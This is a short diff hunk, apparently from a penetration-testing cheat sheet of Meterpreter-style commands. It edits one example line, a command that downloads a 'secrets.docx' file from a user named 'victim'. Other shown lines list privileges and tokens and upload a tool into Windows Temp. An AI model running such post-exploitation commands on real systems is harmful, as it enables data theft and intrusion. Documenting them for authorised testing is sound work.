@@ -180,7 +180,7 @@ getprivs
 token list
 
 # File operations
-download C:\Users\<USER>\Documents\secrets.docx
+download C:\Users\victim\Documents\secrets.docx
 upload /opt/tools/tool.exe C:\Windows\Temp\tool.exe
 ```
 
